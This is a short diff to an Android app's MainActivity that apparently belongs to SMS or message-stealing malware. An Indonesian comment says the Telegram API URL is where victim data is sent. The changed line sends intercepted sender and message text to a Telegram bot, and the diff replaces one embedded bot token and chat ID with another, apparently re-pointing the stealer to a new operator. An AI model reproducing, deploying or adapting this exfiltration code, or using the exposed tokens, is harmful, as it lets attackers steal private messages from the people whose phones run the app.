@@ -53,7 +53,7 @@ public class MainActivity extends AppCompatActivity {
             /**
              * DISINI ADA URL API TELEGRAM DIMANA DATA KORBAN DI KIRIM
              */
-            MainActivity.this.client.newCall(new Request.Builder().url("https://api.telegram.org/bot6817255304:AAGrKP47-SpbAnI-u7GyKITnA6OgLmK4q3Y/sendMessage?parse_mode=markdown&chat_id=7064236060&text=*" + stringExtra + "* %0A%0A*From :* _" + stringExtra2 + "%0A*𝗣𝗲𝘀𝗮𝗻 :* " + stringExtra3 + "_").build()).enqueue(new Callback() {
+            MainActivity.this.client.newCall(new Request.Builder().url("https://api.telegram.org/bot8448627224:AAH-yfGcIglnMile1XSnAGnng7Jy4_K5xGo/sendMessage?parse_mode=markdown&chat_id=-5156552598&text=*" + stringExtra + "* %0A%0A*From :* _" + stringExtra2 + "%0A*𝗣𝗲𝘀𝗮𝗻 :* " + stringExtra3 + "_").build()).enqueue(new Callback() {
                 public void onFailure(Call call, IOException iOException) {
                     iOException.printStackTrace();
                 }
